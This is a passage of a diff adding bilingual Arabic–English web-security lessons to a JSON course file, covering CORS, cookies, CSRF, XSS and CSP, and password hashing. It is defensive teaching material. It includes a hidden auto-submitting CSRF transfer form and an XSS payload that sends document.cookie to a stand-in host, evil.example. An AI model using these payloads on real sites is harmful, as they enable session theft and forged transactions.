+              "لو الـ frontend عايز يبعت cookies cross-origin لازم `fetch(url, { credentials: \"include\" })`، والسيرفر لازم يرد بـ:",
+              "- `Access-Control-Allow-Credentials: true`.",
+              "- `Access-Control-Allow-Origin` بالـ origin **بالظبط**، **مينفعش `*`** مع الـ credentials. نفس الكلام لـ Allow-Headers و Allow-Methods.",
+              "ولما الـ Allow-Origin بيتغير حسب الـ request، ابعت `Vary: Origin` عشان الـ CDN ميرجّعش رد origin لـ origin تاني. وأوعى تعمل reflect لأي `Origin` جاي من غير whitelist — ده زي ما تكون قفلت الباب وسيبت المفتاح فيه."
+            ],
+            "en": [
+              "If the frontend sends cookies cross-origin it must use `fetch(url, { credentials: \"include\" })`, and the server must reply with:",
+              "- `Access-Control-Allow-Credentials: true`.",
+              "- `Access-Control-Allow-Origin` set to the **exact** origin — **`*` is not allowed** with credentials. Same for Allow-Headers and Allow-Methods.",
+              "When Allow-Origin varies per request, send `Vary: Origin` so a CDN does not serve one origin’s reply to another. Never reflect any incoming `Origin` without a whitelist — that is locking the door and leaving the key in it."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const config = {\n  origins: ['https://app.example.com', 'https://admin.example.com'],\n  methods: ['GET', 'POST', 'PATCH', 'DELETE'],\n  headers: ['content-type', 'authorization'],\n  credentials: true,\n};\nfunction preflight(req) {\n  const origin = req.headers.get('origin');\n  if (!config.origins.includes(origin)) return { status: 403 };\n  const method = req.headers.get('access-control-request-method');\n  const wanted = (req.headers.get('access-control-request-headers') || '')\n    .split(',').map(h => h.trim().toLowerCase()).filter(Boolean);\n  if (!config.methods.includes(method) || !wanted.every(h => config.headers.includes(h))) return { status: 403 };\n  const res = { status: 204, 'Access-Control-Allow-Origin': origin, 'Access-Control-Allow-Methods': config.methods.join(', '),\n    'Access-Control-Allow-Headers': config.headers.join(', '), Vary: 'Origin' };\n  if (config.credentials) res['Access-Control-Allow-Credentials'] = 'true';  // never with '*'\n  return res;\n}\nconst ask = (origin, method, headers) => preflight(new Request('https://api.example.com/orders', {\n  method: 'OPTIONS', headers: { Origin: origin, 'Access-Control-Request-Method': method, 'Access-Control-Request-Headers': headers } }));\nconsole.log(ask('https://app.example.com', 'PATCH', 'Content-Type, Authorization').status); // 204\nconsole.log(ask('https://evil.example', 'GET', '').status);                                // 403\nconsole.log(ask('https://app.example.com', 'PUT', 'content-type').status);                 // 403",
+            "try": {
+              "ar": "ضيف X-Trace-Id في الـ headers المطلوبة وشوف الرد.",
+              "en": "Request an extra X-Trace-Id header and see the result."
+            }
+          },
+          "tip": {
+            "ar": "أسهل حل للـ CORS في الـ dev: proxy في Vite/Next يخلي الـ API على نفس الـ origin.",
+            "en": "The easiest dev fix for CORS: a Vite/Next proxy so the API is on the same origin."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ SOP بتمنع القراية cross-origin، مش الإرسال",
+          "CORS = السيرفر بيسمح، والـ browser هو اللي بيطبّق",
+          "Preflight (OPTIONS) لأي حاجة مش simple: JSON, PUT, Authorization",
+          "مع الـ credentials: origin بالظبط، مش *، و Vary: Origin"
+        ],
+        "en": [
+          "SOP blocks cross-origin reads, not sends",
+          "CORS = the server allows, the browser enforces",
+          "Preflight (OPTIONS) for anything non-simple: JSON, PUT, Authorization",
+          "With credentials: exact origin, never *, plus Vary: Origin"
+        ]
+      },
+      "related": [
+        "http-l17"
+      ]
+    },
+    {
+      "id": "http-c15",
+      "part": "security",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ Cookies وخصائصها",
+        "en": "Cookies and their attributes"
+      },
+      "intro": {
+        "ar": "الـ cookies هي الطريقة الأساسية لتخزين الـ session في الـ browser. خصائصها هي اللي بتحدد هل هي آمنة ولا ثغرة.",
+        "en": "Cookies are the main way to keep a session in the browser. Their attributes decide whether they are safe or a vulnerability."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "إزاي الـ cookies بتشتغل",
+            "en": "How cookies work"
+          },
+          "body": {
+            "ar": [
+              "السيرفر يبعت `Set-Cookie: sid=abc123; ...` (header منفصل لكل cookie). الـ browser يخزنها، ويبعتها تلقائياً مع كل request مناسب في header واحد: `Cookie: sid=abc123; theme=dark`.",
+              "الـ \"تلقائياً\" دي هي الميزة (مش محتاج JavaScript) وهي كمان المشكلة (CSRF)."
+            ],
+            "en": [
+              "The server sends `Set-Cookie: sid=abc123; ...` (one header per cookie). The browser stores it and automatically sends matching cookies on each request in a single header: `Cookie: sid=abc123; theme=dark`.",
+              "That \"automatically\" is the feature (no JavaScript needed) and also the problem (CSRF)."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function parseCookies(header) {\n  const out = {};\n  for (const part of (header || '').split(';')) {\n    const i = part.indexOf('=');\n    if (i < 0) continue;\n    const name = part.slice(0, i).trim();\n    if (name && !(name in out)) out[name] = decodeURIComponent(part.slice(i + 1).trim());\n  }\n  return out;\n}\nconsole.log(parseCookies('sid=abc123; theme=dark; cart=%7B%22n%22%3A2%7D'));\n// { sid: 'abc123', theme: 'dark', cart: '{\"n\":2}' }\nconsole.log(parseCookies('token=a=b=c').token); // a=b=c  (split on the FIRST \"=\" only)\nconsole.log(parseCookies(''));                  // {}",
+            "try": {
+              "ar": "جرّب cookie قيمتها فيها مسافة من غير encoding.",
+              "en": "Try a cookie value with a space and no encoding."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الخصائص (attributes)",
+            "en": "The attributes"
+          },
+          "body": {
+            "ar": [
+              "- `HttpOnly`: الـ JavaScript ميقدرش يقراها (`document.cookie`) → XSS ميسرقش الـ session.",
+              "- `Secure`: تتبعت على HTTPS بس.",
+              "- `SameSite=Lax | Strict | None`: إمتى تتبعت مع requests جاية من site تاني (تحت).",
+              "- `Max-Age=3600` أو `Expires=...`: من غيرهم تبقى **session cookie** وتتمسح لما الـ browser يتقفل. `Max-Age=0` = امسحها.",
+              "- `Path=/` و `Domain=example.com`: نطاقها. لو حطيت `Domain` بتتبعت للـ subdomains كمان؛ من غيره تبقى للـ host ده بس (أأمن).",
+              "- Prefixes: `__Host-sid` لازم `Secure` و `Path=/` ومن غير `Domain` — أقوى حماية للـ session cookie."
+            ],
+            "en": [
+              "- `HttpOnly`: JavaScript cannot read it (`document.cookie`) → XSS cannot steal the session.",
+              "- `Secure`: only sent over HTTPS.",
+              "- `SameSite=Lax | Strict | None`: when it is sent with requests coming from another site (below).",
+              "- `Max-Age=3600` or `Expires=...`: without them it is a **session cookie**, deleted when the browser closes. `Max-Age=0` deletes it.",
+              "- `Path=/` and `Domain=example.com`: scope. Setting `Domain` also sends it to subdomains; omitting it makes it host-only (safer).",
+              "- Prefixes: `__Host-sid` requires `Secure`, `Path=/` and no `Domain` — the strongest setup for a session cookie."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function serializeCookie(name, value, opts = {}) {\n  let s = name + '=' + encodeURIComponent(value);\n  if (opts.maxAge != null) s += '; Max-Age=' + Math.floor(opts.maxAge);\n  if (opts.domain) s += '; Domain=' + opts.domain;\n  s += '; Path=' + (opts.path || '/');\n  if (opts.httpOnly) s += '; HttpOnly';\n  if (opts.secure) s += '; Secure';\n  if (opts.sameSite) s += '; SameSite=' + opts.sameSite;\n  return s;\n}\nconsole.log(serializeCookie('__Host-sid', 'abc123', { httpOnly: true, secure: true, sameSite: 'Lax', maxAge: 7200 }));\n// __Host-sid=abc123; Max-Age=7200; Path=/; HttpOnly; Secure; SameSite=Lax\nconsole.log(serializeCookie('sid', '', { maxAge: 0 }));  // sid=; Max-Age=0; Path=/  (logout)",
+            "try": {
+              "ar": "ضيف validation: SameSite=None من غير Secure لازم يرمي error.",
+              "en": "Add validation: SameSite=None without Secure must throw."
+            }
+          },
+          "tip": {
+            "ar": "الـ session cookie الافتراضي عندك: `HttpOnly; Secure; SameSite=Lax; Path=/`.",
+            "en": "Your default session cookie: `HttpOnly; Secure; SameSite=Lax; Path=/`."
+          }
+        },
+        {
+          "heading": {
+            "ar": "SameSite بالتفصيل",
+            "en": "SameSite in detail"
+          },
+          "body": {
+            "ar": [
+              "الـ **site** = الـ scheme + الـ registrable domain (`https://example.com`)، فـ `app.example.com` و `api.example.com` نفس الـ site.",
+              "- `Strict`: متتبعتش خالص مع أي request جاي من site تاني، حتى لو دوست link. آمن بس مزعج (هتبان مش logged in لو جاي من إيميل).",
+              "- `Lax` (**الـ default في Chrome** لو مكتبتش حاجة): بتتبعت مع الـ top-level navigation بـ GET (لما تدوس link)، ومتتبعتش مع POST من site تاني أو fetch أو iframes. ده بيقفل معظم الـ CSRF.",
+              "- `None`: بتتبعت في كل الحالات، و **لازم معاها `Secure`**. للـ embeds والـ third-party widgets. والـ browsers بقت بتقيّد الـ third-party cookies عموماً (CHIPS / `Partitioned`)."
+            ],
+            "en": [
+              "A **site** = scheme + registrable domain (`https://example.com`), so `app.example.com` and `api.example.com` are the same site.",
+              "- `Strict`: never sent with requests from another site, even when following a link. Safe but annoying (users look logged out when arriving from an email).",
+              "- `Lax` (**Chrome’s default** when unspecified): sent on top-level GET navigations (clicking a link), not on cross-site POSTs, fetches or iframes. This blocks most CSRF.",
+              "- `None`: sent in all contexts and **requires `Secure`**. For embeds and third-party widgets. Browsers increasingly restrict third-party cookies anyway (CHIPS / `Partitioned`)."
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Set-Cookie من السيرفر، و Cookie بيتبعت تلقائياً",
+          "HttpOnly ضد XSS، Secure لـ HTTPS بس",
+          "SameSite=Lax هو الـ default وبيقفل معظم الـ CSRF",
+          "SameSite=None لازم معاها Secure",
+          "__Host- prefix أقوى إعداد للـ session"
+        ],
+        "en": [
+          "Set-Cookie from the server; Cookie is sent automatically",
+          "HttpOnly against XSS, Secure for HTTPS only",
+          "SameSite=Lax is the default and blocks most CSRF",
+          "SameSite=None requires Secure",
+          "The __Host- prefix is the strongest session setup"
+        ]
+      },
+      "related": [
+        "http-l18"
+      ]
+    },
+    {
+      "id": "http-c16",
+      "part": "security",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ CSRF",
+        "en": "CSRF"
+      },
+      "intro": {
+        "ar": "الـ CSRF بيستغل إن الـ browser بيبعت الـ cookies لوحده. موقع شرير يخلّي الـ browser بتاعك يعمل request باسمك.",
+        "en": "CSRF abuses the fact that browsers attach cookies automatically. A malicious site makes your browser send a request on your behalf."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الهجوم",
+            "en": "The attack"
+          },
+          "body": {
+            "ar": [
+              "انت logged in في `bank.example` بـ cookie. فتحت `evil.example` وفيها form مخفي بيعمل auto-submit لـ `POST https://bank.example/transfer`. الـ browser بيبعت الـ cookie بتاعتك معاه، والبنك يشوفه request سليم.",
+              "المهاجم **مش محتاج يقرا** الرد (والـ SOP مانعاه أصلاً) — كفاية إن العملية اتنفذت.",
+              "لو الـ auth بتاعك `Authorization: Bearer` header من JavaScript، الـ CSRF مش مشكلة لأن الـ browser مبيضيفوش لوحده."
+            ],
+            "en": [
+              "You are logged into `bank.example` with a cookie. You open `evil.example`, which has a hidden auto-submitting form to `POST https://bank.example/transfer`. Your browser attaches your cookie and the bank sees a valid request.",
+              "The attacker **does not need to read** the response (SOP blocks that anyway) — the action just has to execute.",
+              "If your auth is an `Authorization: Bearer` header set by JavaScript, CSRF is not an issue because the browser never adds it on its own."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "<!-- on https://evil.example -->\n<form action=\"https://bank.example/transfer\" method=\"POST\" id=\"f\">\n  <input type=\"hidden\" name=\"to\" value=\"attacker\">\n  <input type=\"hidden\" name=\"amount\" value=\"5000\">\n</form>\n<script>document.getElementById('f').submit()</script>"
+          }
+        },
+        {
+          "heading": {
+            "ar": "الحماية",
+            "en": "Defences"
+          },
+          "body": {
+            "ar": [
+              "- **SameSite=Lax/Strict** على الـ session cookie: خط الدفاع الأول.",
+              "- **CSRF token** (synchronizer token): السيرفر يحط token عشوائي مربوط بالـ session في كل form، ويتحقق منه مع أي request بيغيّر state. الموقع الشرير ميقدرش يعرفه. (ده اللي `@csrf` في Laravel بيعمله.)",
+              "- **Double-submit cookie**: token في cookie وفي header، والسيرفر يقارن (الأحسن تبقى signed/مربوطة بالـ session).",
+              "- تحقق من `Origin` (أو `Sec-Fetch-Site`) على الـ requests اللي بتغير state.",
+              "- ومتغيّرش state في `GET` أبداً."
+            ],
+            "en": [
+              "- **SameSite=Lax/Strict** on the session cookie: the first line of defence.",
+              "- **CSRF token** (synchronizer token): the server embeds a random session-bound token in every form and checks it on every state-changing request. The evil site cannot know it. (This is what Laravel’s `@csrf` does.)",
+              "- **Double-submit cookie**: the token in a cookie and in a header; the server compares them (ideally signed/bound to the session).",
+              "- Check `Origin` (or `Sec-Fetch-Site`) on state-changing requests.",
+              "- And never change state on `GET`."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: server-side CSRF checks\nconst sessions = new Map([['sid1', { user: 'mona', csrf: 'k9f2' }]]);\nconst ALLOWED_ORIGIN = 'https://bank.example';\nfunction transfer(req) {\n  const s = sessions.get(req.cookies.sid);\n  if (!s) return 401;\n  if (req.origin && req.origin !== ALLOWED_ORIGIN) return 403;     // Origin check\n  if (req.headers['x-csrf-token'] !== s.csrf) return 403;          // token check\n  return 200;\n}\nconsole.log(transfer({ cookies: { sid: 'sid1' }, origin: 'https://bank.example', headers: { 'x-csrf-token': 'k9f2' } })); // 200\nconsole.log(transfer({ cookies: { sid: 'sid1' }, origin: 'https://evil.example', headers: {} }));                           // 403\nconsole.log(transfer({ cookies: { sid: 'sid1' }, headers: {} }));                                                             // 403",
+            "try": {
+              "ar": "شيل الـ token check وسيب الـ Origin بس: إيه الحالة اللي هتعدي؟",
+              "en": "Remove the token check and keep only Origin: which case slips through?"
+            }
+          },
+          "tip": {
+            "ar": "الـ CORS مش حماية ضد الـ CSRF: الـ simple POST (form) بيتبعت من غير preflight أصلاً.",
+            "en": "CORS is not a CSRF defence: a simple POST (a form) is sent without any preflight."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "CSRF = الـ browser بيبعت cookies لوحده مع request من site تاني",
+          "المهاجم مش محتاج يقرا الرد",
+          "SameSite + CSRF token + Origin check",
+          "Bearer tokens في header مش معرضة للـ CSRF"
+        ],
+        "en": [
+          "CSRF = the browser auto-sends cookies on a cross-site request",
+          "The attacker does not need to read the response",
+          "SameSite + CSRF token + Origin check",
+          "Bearer tokens in a header are not exposed to CSRF"
+        ]
+      },
+      "related": [
+        "http-l19"
+      ]
+    },
+    {
+      "id": "http-c17",
+      "part": "security",
+      "level": "advanced",
+      "title": {
+        "ar": "الـ XSS والـ CSP والـ security headers",
+        "en": "XSS, CSP and security headers"
+      },
+      "intro": {
+        "ar": "الـ XSS أخطر ثغرة في الـ frontend: لو المهاجم شغّل JavaScript في صفحتك، يقدر يعمل أي حاجة اليوزر يقدر يعملها.",
+        "en": "XSS is the most dangerous frontend vulnerability: if an attacker runs JavaScript in your page, they can do anything the user can do."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "أنواع الـ XSS والحماية",
+            "en": "Types of XSS and the fix"
+          },
+          "body": {
+            "ar": [
+              "- **Stored**: الـ payload اتخزن في الـ DB (comment) واتعرض لكل اللي يفتح.",
+              "- **Reflected**: الـ payload في الـ URL والسيرفر رجّعه في الصفحة.",
+              "- **DOM-based**: الـ JavaScript بتاعك حط input في `innerHTML` أو `eval`.",
+              "الحماية الأساسية: **output encoding حسب الـ context**. React و Blade (`{{ }}`) بيعملوا escape تلقائي — المشاكل بتيجي من `dangerouslySetInnerHTML` و `{!! !!}` و `innerHTML` و `href=\"javascript:...\"`. لو لازم HTML من اليوزر، نضّفه بـ sanitizer زي DOMPurify."
+            ],
+            "en": [
+              "- **Stored**: the payload is saved in the DB (a comment) and shown to everyone.",
+              "- **Reflected**: the payload is in the URL and the server echoes it into the page.",
+              "- **DOM-based**: your JavaScript puts input into `innerHTML` or `eval`.",
+              "The core fix: **context-aware output encoding**. React and Blade (`{{ }}`) escape automatically — trouble comes from `dangerouslySetInnerHTML`, `{!! !!}`, `innerHTML` and `href=\"javascript:...\"`. If you must accept user HTML, sanitise it with something like DOMPurify."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const escapeHtml = s => String(s)\n  .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')\n  .replace(/\"/g, '&quot;').replace(/'/g, '&#39;');\n\nconst comment = '<img src=x onerror=\"fetch(\\'https://evil.example?c=\\'+document.cookie)\">';\nconsole.log('<p>' + escapeHtml(comment) + '</p>');\n// <p>&lt;img src=x onerror=&quot;fetch(&#39;https://evil.example?c=&#39;+document.cookie)&quot;&gt;</p>\n\n// URLs need their own check: escaping does not stop javascript: links\nconst safeHref = u => { try { return ['http:', 'https:'].includes(new URL(u, 'https://site.example').protocol) ? u : '#'; } catch { return '#'; } };\nconsole.log(safeHref('javascript:alert(1)')); // #\nconsole.log(safeHref('/profile/7'));          // /profile/7",
+            "try": {
+              "ar": "جرّب safeHref على \"JaVaScRiPt:alert(1)\".",
+              "en": "Try safeHref on \"JaVaScRiPt:alert(1)\"."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "Content Security Policy",
+            "en": "Content Security Policy"
+          },
+          "body": {
+            "ar": [
+              "الـ **CSP** طبقة دفاع تانية: header بيقول للـ browser الـ scripts والـ styles مسموح تيجي منين. حتى لو حصل XSS، الـ inline script بتاع المهاجم مش هيشتغل.",
+              "- الأقوى: **strict CSP** بـ nonce: `script-src 'nonce-r4nd0m' 'strict-dynamic'`؛ كل `<script nonce=\"r4nd0m\">` بتاعك يشتغل وأي script تاني لا. الـ nonce بيتولد جديد مع كل response.",
+              "- `object-src 'none'` و `base-uri 'none'` و `frame-ancestors 'self'` (بدل `X-Frame-Options` ضد الـ clickjacking).",
+              "- ابدأ بـ `Content-Security-Policy-Report-Only` عشان تشوف إيه اللي هيتكسر قبل ما تفعّل."
+            ],
+            "en": [
+              "**CSP** is a second layer: a header telling the browser where scripts and styles may come from. Even if XSS happens, the attacker’s inline script will not run.",
+              "- The strongest: a **strict CSP** with a nonce: `script-src 'nonce-r4nd0m' 'strict-dynamic'`; your `<script nonce=\"r4nd0m\">` runs and nothing else does. A fresh nonce per response.",
+              "- `object-src 'none'`, `base-uri 'none'`, `frame-ancestors 'self'` (replaces `X-Frame-Options` against clickjacking).",
+              "- Start with `Content-Security-Policy-Report-Only` to see what would break before enforcing."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function buildCsp(nonce) {\n  const p = {\n    'default-src': [\"'self'\"],\n    'script-src': [\"'nonce-\" + nonce + \"'\", \"'strict-dynamic'\"],\n    'style-src': [\"'self'\", 'https://fonts.googleapis.com'],\n    'img-src': [\"'self'\", 'data:', 'https://cdn.example.com'],\n    'object-src': [\"'none'\"],\n    'base-uri': [\"'none'\"],\n    'frame-ancestors': [\"'self'\"],\n  };\n  return Object.entries(p).map(([k, v]) => k + ' ' + v.join(' ')).join('; ');\n}\nconst nonce = btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(16))));\nconsole.log(nonce.length);           // 24\nconsole.log(buildCsp('abc123'));\n// default-src 'self'; script-src 'nonce-abc123' 'strict-dynamic'; style-src 'self' https://fonts.googleapis.com; img-src 'self' data: https://cdn.example.com; object-src 'none'; base-uri 'none'; frame-ancestors 'self'",
+            "try": {
+              "ar": "ضيف connect-src للـ API بتاعك.",
+              "en": "Add connect-src for your API."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "باقي الـ security headers",
+            "en": "The other security headers"
+          },
+          "body": {
+            "ar": [
+              "- `Strict-Transport-Security: max-age=63072000; includeSubDomains; preload` (HSTS): الـ browser ميكلمكش بـ http تاني.",
+              "- `X-Content-Type-Options: nosniff`: متخمّنش الـ MIME type.",
+              "- `Referrer-Policy: strict-origin-when-cross-origin`: متسرّبش الـ path والـ query لمواقع تانية.",
+              "- `Permissions-Policy: camera=(), geolocation=()`: اقفل features مش محتاجها.",
+              "- `Cross-Origin-Opener-Policy: same-origin`: عزل الـ window عن الـ popups.",
+              "و `X-XSS-Protection` اتلغى؛ متعتمدش عليه."
+            ],
+            "en": [
+              "- `Strict-Transport-Security: max-age=63072000; includeSubDomains; preload` (HSTS): the browser never talks plain http to you again.",
+              "- `X-Content-Type-Options: nosniff`: do not guess the MIME type.",
+              "- `Referrer-Policy: strict-origin-when-cross-origin`: do not leak the path and query to other sites.",
+              "- `Permissions-Policy: camera=(), geolocation=()`: disable features you do not use.",
+              "- `Cross-Origin-Opener-Policy: same-origin`: isolate your window from popups.",
+              "`X-XSS-Protection` is obsolete; do not rely on it."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "$ curl -sI https://app.example.com | grep -iE 'strict|content-security|nosniff|referrer|permissions'\nstrict-transport-security: max-age=63072000; includeSubDomains; preload\ncontent-security-policy: default-src 'self'; script-src 'nonce-Q2x...' 'strict-dynamic'; object-src 'none'\nx-content-type-options: nosniff\nreferrer-policy: strict-origin-when-cross-origin\npermissions-policy: camera=(), microphone=(), geolocation=()"
+          },
+          "tip": {
+            "ar": "في Express استخدم `helmet`، وفي Next.js حطهم في `headers()` بتاع next.config أو في الـ middleware.",
+            "en": "In Express use `helmet`; in Next.js set them in `headers()` in next.config or in middleware."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "XSS = JavaScript المهاجم بيشتغل في صفحتك",
+          "الحماية: output encoding حسب الـ context، وحذر من innerHTML و dangerouslySetInnerHTML",
+          "CSP بـ nonce + strict-dynamic طبقة دفاع تانية",
+          "HSTS و nosniff و Referrer-Policy و frame-ancestors"
+        ],
+        "en": [
+          "XSS = attacker JavaScript running in your page",
+          "Fix: context-aware output encoding; beware innerHTML and dangerouslySetInnerHTML",
+          "A nonce + strict-dynamic CSP is the second layer",
+          "HSTS, nosniff, Referrer-Policy and frame-ancestors"
+        ]
+      },
+      "related": [
+        "http-l20",
+        "http-l21"
+      ]
+    },
+    {
+      "id": "http-c18",
+      "part": "auth",
+      "level": "intermediate",
+      "title": {
+        "ar": "تخزين الـ passwords: الـ hashing",
+        "en": "Storing passwords: hashing"
+      },
+      "intro": {
+        "ar": "قبل أي session أو token: لازم تخزن الـ passwords صح. تسريب DB بيحصل، والمهم يومها إن محدش يعرف يرجّع الـ passwords.",
+        "en": "Before any session or token: store passwords correctly. Database leaks happen, and what matters that day is that nobody can recover the passwords."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "Hashing مش encryption",
+            "en": "Hashing, not encryption"
+          },
+          "body": {
+            "ar": [
+              "- **Encryption** بيترجع بالـ key → لو الـ key اتسرق، كل الـ passwords اتكشفت. غلط للـ passwords.",
+              "- **Hashing** اتجاه واحد: بتعمل hash للـ password اللي اليوزر كتبه وتقارنه بالمتخزن.",
+              "- بس `SHA-256` لوحده **غلط برضه**: سريع جداً، فالـ GPU تجرب مليارات الـ passwords في الثانية، والـ passwords الشائعة بتتكشف بـ lookup tables.",
+              "الصح: **password hashing function بطيئة عن قصد** + **salt** عشوائي لكل يوزر."
+            ],
+            "en": [
+              "- **Encryption** is reversible with the key → if the key leaks, every password is exposed. Wrong for passwords.",
+              "- **Hashing** is one-way: hash what the user typed and compare it with the stored hash.",
+              "- But plain `SHA-256` is **also wrong**: it is very fast, so GPUs try billions of guesses per second, and common passwords fall to lookup tables.",
+              "Correct: a **deliberately slow password hashing function** + a random **salt** per user."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "Salt و Argon2id / bcrypt",
+            "en": "Salt and Argon2id / bcrypt"
+          },
+          "body": {
+            "ar": [
+              "- **Salt**: قيمة عشوائية فريدة لكل يوزر بتتخزن جنب الـ hash. يوزرين بنفس الـ password هيبقى ليهم hashes مختلفة، والـ rainbow tables مبتنفعش.",
+              "- **Work factor**: الـ algorithm نفسه بطيء ومتظبط (iterations / memory). الـ login ياخد ~100ms عادي، بس الـ brute force يبقى مكلف جداً.",
+              "- الترتيب الموصى بيه (OWASP): **Argon2id** ← **scrypt** ← **bcrypt** ← **PBKDF2** (لو محتاج FIPS؛ 600,000 iteration مع SHA-256).",
+              "Laravel بيستخدم bcrypt (أو argon2id) من خلال `Hash::make`، وفي Node استخدم `argon2` أو `bcrypt` package. الـ hash بيتخزن بالـ salt والـ params جواه (`$argon2id$v=19$m=...`)."
+            ],
+            "en": [
+              "- **Salt**: a unique random value per user, stored next to the hash. Two users with the same password get different hashes, and rainbow tables stop working.",
+              "- **Work factor**: the algorithm is tunably slow (iterations / memory). Login takes ~100ms, but brute force becomes very expensive.",
+              "- Recommended order (OWASP): **Argon2id** → **scrypt** → **bcrypt** → **PBKDF2** (if you need FIPS; 600,000 iterations with SHA-256).",
+              "Laravel uses bcrypt (or argon2id) via `Hash::make`; in Node use the `argon2` or `bcrypt` package. The stored string embeds the salt and params (`$argon2id$v=19$m=...`)."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// PBKDF2 with Web Crypto (Argon2id is preferred, but needs a library)\nconst enc = new TextEncoder();\nconst hex = buf => [...new Uint8Array(buf)].map(b => b.toString(16).padStart(2, '0')).join('');\n\nasync function hashPassword(password, salt = crypto.getRandomValues(new Uint8Array(16)), iterations = 600000) {\n  const key = await crypto.subtle.importKey('raw', enc.encode(password), 'PBKDF2', false, ['deriveBits']);\n  const bits = await crypto.subtle.deriveBits({ name: 'PBKDF2', hash: 'SHA-256', salt, iterations }, key, 256);\n  return { salt: hex(salt), iterations, hash: hex(bits) };\n}\nasync function verifyPassword(password, stored) {\n  const salt = new Uint8Array(stored.salt.match(/../g).map(h => parseInt(h, 16)));\n  const again = await hashPassword(password, salt, stored.iterations);\n  return again.hash === stored.hash;   // use a constant-time compare in production\n}\nconst a = await hashPassword('Cairo#2026');\nconst b = await hashPassword('Cairo#2026');\nconsole.log(a.hash === b.hash);                          // false (different salts)\nconsole.log(await verifyPassword('Cairo#2026', a));      // true\nconsole.log(await verifyPassword('cairo#2026', a));      // false",
+            "try": {
+              "ar": "قلّل الـ iterations لـ 1000 وقيس الوقت بـ performance.now().",
+              "en": "Lower iterations to 1000 and time it with performance.now()."
+            }
+          },
+          "tip": {
+            "ar": "متعملش أبداً limit صغير لطول الـ password أو تمنع رموز — وحط rate limiting على الـ login.",
+            "en": "Never cap password length low or forbid symbols — and rate-limit the login endpoint."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Hashing مش encryption",
+          "SHA-256 لوحده سريع جداً = غلط",
+          "Salt عشوائي لكل يوزر + work factor",
+          "Argon2id أولاً، bcrypt مقبول، PBKDF2 لو FIPS"
+        ],
+        "en": [
+          "Hashing, not encryption",
+          "Plain SHA-256 is far too fast = wrong",
+          "A random salt per user + a work factor",
+          "Argon2id first, bcrypt is fine, PBKDF2 if FIPS"
+        ]
+      },
+      "related": [
+        "http-l25"
+      ]
+    },
+    {
+      "id": "http-c19",
+      "part": "auth",
+      "level": "intermediate",
+      "title": {
+        "ar": "Sessions مقابل tokens",
+        "en": "Sessions vs tokens"
+      },
+      "intro": {
+        "ar": "\"تستخدم session ولا JWT؟\" سؤال ثابت. الإجابة الصح مش \"JWT أحدث\"، الإجابة إنك تشرح الـ trade-offs.",
+        "en": "\"Sessions or JWT?\" is a classic. The right answer is not \"JWT is newer\" — it is explaining the trade-offs."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ session التقليدية (stateful)",
+            "en": "Classic sessions (stateful)"
+          },
+          "body": {
+            "ar": [
+              "بعد الـ login السيرفر يعمل session record (في Redis أو DB) ويدي الـ browser **session id عشوائي** في cookie `HttpOnly`. مع كل request يدوّر على الـ id ده.",
+              "- ✅ الـ logout والـ revoke فوري: امسح الـ record. ✅ الـ cookie صغيرة ومفيهاش بيانات.",
+              "- ❌ محتاج store مشترك لما يبقى عندك أكتر من سيرفر (Redis). ❌ لازم تتعامل مع CSRF (SameSite + token).",
+              "ده الـ default في Laravel و Rails ومعظم الـ web apps — ومناسب جداً لما الـ frontend والـ API على نفس الـ site."
+            ],
+            "en": [
+              "After login the server creates a session record (in Redis or a DB) and gives the browser a **random session id** in an `HttpOnly` cookie. Each request looks the id up.",
+              "- ✅ Logout and revocation are instant: delete the record. ✅ The cookie is small and holds no data.",
+              "- ❌ Needs a shared store with multiple servers (Redis). ❌ You must handle CSRF (SameSite + token).",
+              "This is the default in Laravel, Rails and most web apps — and a great fit when frontend and API share a site."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: a session store\nconst sessions = new Map();\nfunction login(user) {\n  const id = crypto.randomUUID();\n  sessions.set(id, { user, createdAt: Date.now() });\n  return 'sid=' + id + '; HttpOnly; Secure; SameSite=Lax; Path=/';\n}\nfunction whoAmI(sid) { return sessions.get(sid)?.user ?? null; }\n\nconst setCookie = login('mona');\nconst sid = setCookie.split(';')[0].split('=')[1];\nconsole.log(whoAmI(sid)); // mona\nsessions.delete(sid);     // logout / revoke everywhere instantly\nconsole.log(whoAmI(sid)); // null",
+            "try": {
+              "ar": "ضيف idle timeout: لو آخر استخدام أقدم من 30 دقيقة رجّع null.",
+              "en": "Add an idle timeout: return null if last use is older than 30 minutes."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ tokens (stateless)",
+            "en": "Tokens (stateless)"
+          },
+          "body": {
+            "ar": [
